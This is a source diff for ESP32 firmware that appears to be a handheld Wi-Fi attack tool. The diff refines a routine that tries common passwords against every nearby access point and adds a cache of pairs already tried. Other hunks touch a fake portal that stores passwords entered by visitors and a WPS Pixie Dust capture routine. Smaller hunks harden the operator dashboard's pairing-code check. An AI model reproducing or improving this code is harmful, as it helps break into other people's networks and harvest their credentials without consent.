@@ -24,6 +24,7 @@
 #include <esp_wps.h>
 #include <errno.h>
 #include <lwip/sockets.h>
+#include <string.h>
 #include <vector>
 
 #include "config.h"
@@ -183,7 +184,6 @@ void waitBootRelease(uint32_t timeoutMs = 1500) {
     delay(10);
 }
 String gPairCode;   // 4-digit code printed on the panel; the dashboard needs it
-bool gPairDirty = false;
 uint8_t gControlCh = 6;
 uint8_t gDefaultApMac[6] = {0};
 bool gDefaultMacValid = false;
@@ -367,6 +367,7 @@ int gPtKey = 0;
 int gPtStarted = -1;
 int gPtTried = 0;
 int gPtOk = 0;
+int gPtSkip = 0;
 uint32_t gPtAt = 0;
 String gPtLog;
 
@@ -377,7 +378,6 @@ WpsAp gWps[16];
 int gWpsCount = 0;
 portMUX_TYPE gWpsMux = portMUX_INITIALIZER_UNLOCKED;
 String gWpsSsid;
-String gPtFail;
 uint8_t gWpsMsg = 0;
 char gPkeHex[2 * 192 + 1] = {0};
 char gPkrHex[2 * 192 + 1] = {0};
@@ -574,6 +574,14 @@ class FastWebServer : public WebServer {
 
  public:
   explicit FastWebServer(uint16_t port) : WebServer(port) {}
+  ~FastWebServer() override { freeReqBuf(); }
+  void close() override {
+    freeReqBuf();
+    _currentClient = WiFiClient();
+    _currentUpload.reset();
+    _currentRaw.reset();
+    WebServer::close();
+  }
 
   size_t _currentClientWrite(const char *b, size_t l) override {
     return txBounded((const uint8_t *)b, l);
@@ -711,6 +719,8 @@ String credEscape(const String &in) {
     char c = in[i];
     if (c == '%') out += "%25";
     else if (c == '|') out += "%7C";
+    else if (c == '\n') out += "%0A";
+    else if (c == '\r') out += "%0D";
     else out += c;
   }
   return out;
@@ -724,6 +734,8 @@ String credUnescape(const String &in) {
       char a = in[i + 1], b = in[i + 2];
       if (a == '2' && b == '5') { out += '%'; i += 2; continue; }
       if (a == '7' && (b == 'C' || b == 'c')) { out += '|'; i += 2; continue; }
+      if (a == '0' && (b == 'A' || b == 'a')) { out += '\n'; i += 2; continue; }
+      if (a == '0' && (b == 'D' || b == 'd')) { out += '\r'; i += 2; continue; }
     }
     out += in[i];
   }
@@ -1262,10 +1274,8 @@ static void webHop(uint32_t periodMs, uint32_t offMs) {
 
 // credential test state machine
 // --------------------------------------------------------------------------
-const char *kKeys[] = {"12345678",   "123456789", "1234567890", "password",
-                       "password1",  "qwerty123", "11111111",   "00000000",
-                       "admin123",   "1234abcd",  "12345678a",  "internet"};
-const int kKeyCount = sizeof(kKeys) / sizeof(kKeys[0]);
+const char *const *kKeys = wifi_tests::kPtKeys;
+const int kKeyCount = wifi_tests::kPtKeyCount;
 
 void ptLeaveSta() {
   WiFi.disconnect(false, true);
@@ -1277,14 +1287,15 @@ void ptLeaveSta() {
 }
 
 void ptReset() {
+  wifi_tests::ptCacheFlush();
   gPt = PT_OFF;
   gPtAp = 0;
   gPtKey = 0;
   gPtTried = 0;
   gPtOk = 0;
+  gPtSkip = 0;
   gPtLog = "";
   gPtStarted = -1;
-  gPtFail = "";
   ptLeaveSta();
 }
 
@@ -1296,76 +1307,123 @@ void ptStart() {
   }
   stopAll();
   if (gApOn) WiFi.mode(WIFI_AP_STA);
-  Preferences failPrefs;
-  if (failPrefs.begin("cydpasstest", true)) {
-    gPtFail = failPrefs.getString("fail", "");
-    failPrefs.end();
-  } else {
-    gPtFail = "";
-  }
+  wifi_tests::ptCacheLoad("web");
   gPt = PT_RUN;
   gPtAp = 0;
   gPtKey = 0;
   gPtTried = 0;
   gPtOk = 0;
+  gPtSkip = 0;
   gPtLog = "";
   gPtStarted = -1;
   gPtAt = millis();
 }
 
-bool ptFailHas(const char *k) {
-  int st = 0;
-  while (st < (int)gPtFail.length()) {
-    int en = gPtFail.indexOf(',', st);
-    if (en < 0) en = gPtFail.length();
-    if (gPtFail.substring(st, en) == k) return true;
-    st = en + 1;
-  }
-  return false;
-}
-
-void ptFailAdd(const char *k) {
-  if (ptFailHas(k)) return;
-  if (gPtFail.length()) gPtFail += ",";
-  gPtFail += k;
-  while (gPtFail.length() > 400) {
-    int c = gPtFail.indexOf(',');
-    if (c < 0) { gPtFail = ""; break; }
-    gPtFail = gPtFail.substring(c + 1);
-  }
-  Preferences p;
-  if (p.begin("cydpasstest", false)) {
-    p.putString("fail", gPtFail);
-    p.end();
-  }
-}
-
 void ptStep() {
   if (gPt != PT_RUN) return;
-  if (gPtAp >= gScanCount) {
-    gPt = PT_DONE;
-    ptLeaveSta();
-    return;
-  }
-  if (strcmp(gScan[gPtAp].ssid, "(hidden)") == 0) {
-    gPtAp++;
-    gPtKey = 0;
-    gPtStarted = -1;
-    return;
-  }
-  ScanEntry &ap = gScan[gPtAp];
-  char bkey[13];
-  snprintf(bkey, sizeof(bkey), "%02X%02X%02X%02X%02X%02X", ap.bssid[0],
-           ap.bssid[1], ap.bssid[2], ap.bssid[3], ap.bssid[4], ap.bssid[5]);
-  if (ptFailHas(bkey)) {
-    gPtAp++;
-    gPtKey = 0;
-    gPtStarted = -1;
-    return;
-  }
-  const bool open = ap.open;
-  const int key = gPtAp * 100 + gPtKey;
-  if (gPtStarted != key) {
+  for (;;) {
+    if (gPtAp >= gScanCount) {
+      wifi_tests::ptCacheFlush();
+      gPt = PT_DONE;
+      ptLeaveSta();
+      return;
+    }
+    if (strcmp(gScan[gPtAp].ssid, "(hidden)") == 0) {
+      gPtAp++;
+      gPtKey = 0;
+      gPtStarted = -1;
+      continue;
+    }
+    ScanEntry &ap = gScan[gPtAp];
+    char bkey[13];
+    snprintf(bkey, sizeof(bkey), "%02X%02X%02X%02X%02X%02X", ap.bssid[0],
+             ap.bssid[1], ap.bssid[2], ap.bssid[3], ap.bssid[4], ap.bssid[5]);
+    const char *ssid = ap.ssid;
+    const bool open = ap.open;
+    const int key = gPtAp * 100 + gPtKey;
+    if (gPtStarted == key) {
+      const char *cachePass = open ? "(open)" : kKeys[gPtKey];
+      if (WiFi.status() == WL_CONNECTED) {
+        wifi_tests::ptCacheMark(ssid, bkey, cachePass, true);
+        wifi_tests::ptCacheFlush();
+        String found = String(ap.ssid) + " = " + cachePass;
+        gPtOk++;
+        if (gPtLog.length() < 1500) gPtLog += found + "\n";
+        saveCred(String(ap.ssid), cachePass);
+        wifi_tests::railPush(ap.ssid, cachePass);
+        WiFi.disconnect(false, true);
+        gPtAp++;
+        gPtKey = 0;
+        gPtStarted = -1;
+        return;
+      }
+      const uint32_t limit = open ? 3500 : 6500;
+      const uint32_t elapsed = millis() - gPtAt;
+      wl_status_t st = WiFi.status();
+      const bool earlyFail = elapsed > 1200 && st == WL_CONNECT_FAILED;
+      const bool earlyGone = elapsed > 1200 && st == WL_NO_SSID_AVAIL;
+      if (elapsed > limit || earlyFail || earlyGone) {
+        WiFi.disconnect(false, true);
+        bool transient = earlyGone || st == WL_NO_SSID_AVAIL;
+        if (!transient) wifi_tests::ptCacheMark(ssid, bkey, cachePass, false);
+        bool nextAp = open || transient;
+        if (!open && !transient) {
+          gPtKey++;
+          if (gPtKey >= kKeyCount) {
+            gPtKey = 0;
+            nextAp = true;
+          }
+        }
+        if (nextAp) {
+          gPtAp++;
+          gPtKey = 0;
+          wifi_tests::ptCacheFlush();
+        }
+        gPtStarted = -1;
+        continue;
+      }
+      return;
+    }
+    int hit = -1;
+    if (open) {
+      if (wifi_tests::ptCacheIsHit(ssid, bkey, "(open)"))
+        hit = wifi_tests::kPtOpenSlot;
+    } else {
+      for (int i = 0; i < kKeyCount; i++) {
+        if (wifi_tests::ptCacheIsHit(ssid, bkey, kKeys[i])) {
+          hit = i;
+          break;
+        }
+      }
+    }
+    if (hit >= 0) {
+      const char *pass =
+          hit == wifi_tests::kPtOpenSlot ? "(open)" : kKeys[hit];
+      String found = String(ap.ssid) + " = " + pass + " (cached)";
+      gPtOk++;
+      gPtSkip++;
+      if (gPtLog.length() < 1500) gPtLog += found + "\n";
+      gPtAp++;
+      gPtKey = 0;
+      gPtStarted = -1;
+      continue;
+    }
+    const char *cachePass = open ? "(open)" : kKeys[gPtKey];
+    if (wifi_tests::ptCacheHas(ssid, bkey, cachePass)) {
+      gPtSkip++;
+      if (open) {
+        gPtAp++;
+        gPtKey = 0;
+      } else {
+        gPtKey++;
+        if (gPtKey >= kKeyCount) {
+          gPtKey = 0;
+          gPtAp++;
+        }
+      }
+      gPtStarted = -1;
+      continue;
+    }
     gPtStarted = key;
     gPtTried++;
     WiFi.disconnect(false, true);
@@ -1373,37 +1431,6 @@ void ptStep() {
     WiFi.begin(ap.ssid, pass, ap.ch, ap.bssid);
     gPtAt = millis();
     return;
-  }
-  if (WiFi.status() == WL_CONNECTED) {
-    String found = String(ap.ssid) + " = " +
-                   (open ? String("(open)") : String(kKeys[gPtKey]));
-    gPtOk++;
-    if (gPtLog.length() < 1500) gPtLog += found + "\n";
-    saveCred(String(ap.ssid), open ? String("(open)") : String(kKeys[gPtKey]));
-    wifi_tests::railPush(ap.ssid, open ? "(open)" : kKeys[gPtKey]);
-    WiFi.disconnect(false, true);
-    gPtAp++;
-    gPtKey = 0;
-    gPtStarted = -1;
-    return;
-  }
-  const uint32_t limit = open ? 3500 : 6500;
-  if (millis() - gPtAt > limit) {
-    WiFi.disconnect(false, true);
-    if (open) {
-      ptFailAdd(bkey);
-      gPtAp++;
-      gPtKey = 0;
-    } else {
-      gPtKey++;
-      if (gPtKey >= kKeyCount) {
-        ptFailAdd(bkey);
-        gPtKey = 0;
-        gPtAp++;
-      }
-    }
-    gPtStarted = -1;
-    gPtAt = millis();
   }
 }
 
@@ -1637,16 +1664,18 @@ bool wpsPixieStart(int idx) {
   esp_wifi_set_channel(target.ch, WIFI_SECOND_CHAN_NONE);
 
   wifi_config_t cfg = {};
-  strncpy((char *)cfg.sta.ssid, target.ssid, sizeof(cfg.sta.ssid) - 1);
+  size_t slen = strnlen(target.ssid, sizeof(cfg.sta.ssid));
+  memcpy(cfg.sta.ssid, target.ssid, slen);
   memcpy(cfg.sta.bssid, target.bssid, 6);
   cfg.sta.bssid_set = 1;
   cfg.sta.channel = target.ch;
-  esp_wifi_set_config(WIFI_IF_STA, &cfg);
-
-  // The zeroed struct has no crypto_funcs table; INIT_DEFAULT fills it.
-  esp_wps_config_t wc = WPS_CONFIG_INIT_DEFAULT(WPS_TYPE_PIN);
-  esp_err_t wpsErr = esp_wifi_wps_enable(&wc);
-  if (wpsErr == ESP_OK) wpsErr = esp_wifi_wps_start(0);
+  esp_err_t wpsErr = esp_wifi_set_config(WIFI_IF_STA, &cfg);
+  if (wpsErr == ESP_OK) {
+    // The zeroed struct has no crypto_funcs table; INIT_DEFAULT fills it.
+    esp_wps_config_t wc = WPS_CONFIG_INIT_DEFAULT(WPS_TYPE_PIN);
+    wpsErr = esp_wifi_wps_enable(&wc);
+    if (wpsErr == ESP_OK) wpsErr = esp_wifi_wps_start(0);
+  }
 #ifdef CYD_DEBUG
   Serial.printf("[WPS] enable=%d\n", (int)wpsErr);
 #endif
@@ -1915,6 +1944,13 @@ void portalBegin() {
       return;
     }
     if (pass.length() > 64) pass.remove(64);  // NVS log entry stays capped
+    for (size_t i = 0; i < pass.length(); i++) {
+      uint8_t c = (uint8_t)pass[i];
+      if (c < 0x20 || c > 0x7e) {
+        portalPage(true, "That password contains unsupported characters.");
+        return;
+      }
+    }
     markVisitorDone(key);
     gPortalHits++;
     // Reply first; NVS + device-screen rail are flushed right after handleClient.
@@ -3422,8 +3458,8 @@ async function poll(){
   $('#devs').innerHTML=dev.length?dev.map(d=>`<div class="item"><span class="grow mono">${esc(d.ip)}</span><span class="badge">${esc(d.os)}</span></div>`).join(''):'<div class="empty">No visitors yet</div>';
   if(tab==='portal'&&credLoaded&&hits!==prevHits&&prevHits>=0)loadCreds();
   prevHits=hits;
-  const ptR=pt.startsWith('running'),ptD=pt.startsWith('done'),ptv=pt.split(' ')[1]||'';
-  T('#ptN',ptR||ptD?(ptR?'Running':'Done')+(ptv?' - '+ptv:''):'Not running');$('#ptN').className='v'+(ptR?' hot':'');
+  const ptR=pt.startsWith('running'),ptD=pt.startsWith('done'),ptv=pt.split(' ')[1]||'',pts=+s.ptskip||0;
+  T('#ptN',ptR||ptD?(ptR?'Running':'Done')+(ptv?' - '+ptv+(pts?' / '+pts+' skipped':''):''):'Not running');$('#ptN').className='v'+(ptR?' hot':'');
   T('#ptlog',s.ptlog||'');T('#mPt',ptR?pt:ptD?'done':'');
   const wsS=ws.startsWith('scanning'),wsC=ws.startsWith('capturing');
   T('#wpsst',wsS?'Scanning...':wsC?'Capturing...':ws.startsWith('done')?'Done - '+ws.replace('done','').trim()+' found':'Not running');$('#wpsst').className='v'+(wsS||wsC?' hot':'');
@@ -3590,29 +3626,46 @@ poll();setInterval(poll,1200);
 // The AP being up is not authorisation: anyone in radio range can reach the
 // dashboard, so control and private data need the code shown on the panel.
 bool pairOk() {
-  static uint8_t fails = 0, lockLevel = 0;
-  static uint32_t lockedUntil = 0;
+  struct Entry { uint32_t ip = 0; uint8_t fails = 0, level = 0; uint32_t lockedUntil = 0; };
+  static Entry tab[8];
   if (gPairCode.length() == 0) return false;
-  if ((int32_t)(millis() - lockedUntil) < 0) return false;
   String k = server.arg("k");
   if (k.length() == 0) k = server.header("X-Pair");
-  if (k.length() && k == gPairCode) {
-    fails = 0;
-    lockLevel = 0;
-    return true;
-  }
-  if (k.length()) {
-    // Exponential lockout: 8 tries cost 30 s, then 60/120/... up to 15 min.
-    if (++fails >= 8) {
-      fails = 0;
-      if (lockLevel < 6) lockLevel++;
-      uint32_t secs = 30UL << (lockLevel - 1);
-      if (secs > 900) secs = 900;
-      lockedUntil = millis() + secs * 1000UL;
-      // Lockout burns the guessed code: rotate it and refresh the panel.
-      gPairCode = String(1000 + (esp_random() % 9000));
-      gPairDirty = true;
+  if (k.length() == gPairCode.length()) {
+    uint8_t diff = 0;
+    for (size_t i = 0; i < k.length(); i++)
+      diff |= (uint8_t)(k[i] ^ gPairCode[i]);
+    if (diff == 0) {
+      uint32_t ip = (uint32_t)server.client().remoteIP();
+      for (auto &e : tab)
+        if (e.ip == ip) { e.fails = e.level = 0; e.lockedUntil = 0; }
+      return true;
     }
+  }
+  if (!k.length()) return false;
+  uint32_t ip = (uint32_t)server.client().remoteIP();
+  uint32_t now = millis();
+  Entry *st = nullptr;
+  for (auto &e : tab) if (e.ip == ip) { st = &e; break; }
+  if (!st) for (auto &e : tab) if (e.ip == 0) { e.ip = ip; st = &e; break; }
+  if (!st) {
+    for (auto &e : tab)
+      if (e.lockedUntil == 0 || (int32_t)(now - e.lockedUntil) >= 0) {
+        e = Entry{};
+        e.ip = ip;
+        st = &e;
+        break;
+      }
+  }
+  if (!st) return false;
+  if (st->lockedUntil && (int32_t)(now - st->lockedUntil) < 0) return false;
+  st->lockedUntil = 0;
+  if (++st->fails >= 8) {
+    st->fails = 0;
+    if (st->level < 6) st->level++;
+    uint32_t secs = 30UL << (st->level - 1);
+    if (secs > 900) secs = 900;
+    st->lockedUntil = now + secs * 1000UL;
   }
   return false;
 }
@@ -3719,6 +3772,7 @@ void beginApi() {
     j += "],";
     j += "\"pt\":\"" + String(gPt == PT_RUN ? "running" : gPt == PT_DONE ? "done" : "idle") +
          " " + String(gPtTried) + "/" + String(gPtOk) + "\",";
+    j += "\"ptskip\":" + String(gPtSkip) + ",";
     j += "\"ptlog\":\"" + jsonEscape(gPtLog) + "\",";
     j += "\"wps\":\"" + String(gWpsState == WPS_SCAN ? "scanning" : gWpsState == WPS_RUN ? "capturing" : gWpsState == WPS_DONE ? "done " + String(wpsCount()) : "off") + "\",";
     uint8_t wpsMsg;
@@ -4038,6 +4092,7 @@ void beginApi() {
       gPortalHits = 0;
       portalPendReset();
       wifi_tests::railClear();
+      wifi_tests::ptCacheForgetHits();
       if (sdMount()) {
         if (!SD.remove("/cyd-log.txt") && !sdCardAlive()) sdUnmount();
       }
@@ -4112,9 +4167,8 @@ void beginApi() {
     Preferences p;
     bool ok = false;
     if (p.begin("cydweb", false)) {
-      p.putString("pass", v);
+      ok = p.putString("pass", v) == v.length();
       p.end();
-      ok = true;
     }
     server.send(200, "application/json", ok ? "{\"ok\":true}" : "{\"ok\":false}");
   };
@@ -4373,7 +4427,7 @@ void control(UI &ui) {
   gMode = M_IDLE;
   resetPortalRuntime();
   gPt = PT_OFF;
-  gPtFail = "";
+  gPtSkip = 0;
   portENTER_CRITICAL(&gWpsMux);
   gWpsCount = 0;
   portEXIT_CRITICAL(&gWpsMux);
@@ -4442,13 +4496,12 @@ void control(UI &ui) {
   gPeekCh = 0;
   syncHop();
   gPairCode = String(1000 + (esp_random() % 9000));
-  gPairDirty = false;
   beginApi();
   server.begin();   // every control() visit reopens the listener
 
   auto drawInfo = [&]() {
     t.fillScreen(C_BG);
-    ui.header("WEB CTRL", true);
+    ui.header("WEB CTRL", false);
     t.setTextDatum(TL_DATUM);
     t.setTextColor(C_MUTED, C_BG);
     t.drawString("SSID", 12, 42, 1);
@@ -4555,12 +4608,7 @@ void control(UI &ui) {
           ptStart();
         } else {
           ptReset();
-          gPtFail = "";
-          Preferences failPrefs;
-          if (failPrefs.begin("cydpasstest", false)) {
-            failPrefs.remove("fail");
-            failPrefs.end();
-          }
+          wifi_tests::ptCacheClear();
         }
       }
     }
@@ -4684,11 +4732,6 @@ void control(UI &ui) {
       drawInfo();
       if (bootExit()) { exitNow = true; break; }
       lastDraw = 0;
-    } else if (!ssOn && gPairDirty) {
-      gPairDirty = false;
-      drawInfo();
-      lastDraw = millis();
-      if (bootExit()) { exitNow = true; break; }
     } else if (!ssOn && millis() - lastDraw > (gPortalOn ? 1500u : 400u)) {
       lastDraw = millis();
       t.fillRect(0, 172, W, 50, C_BG);
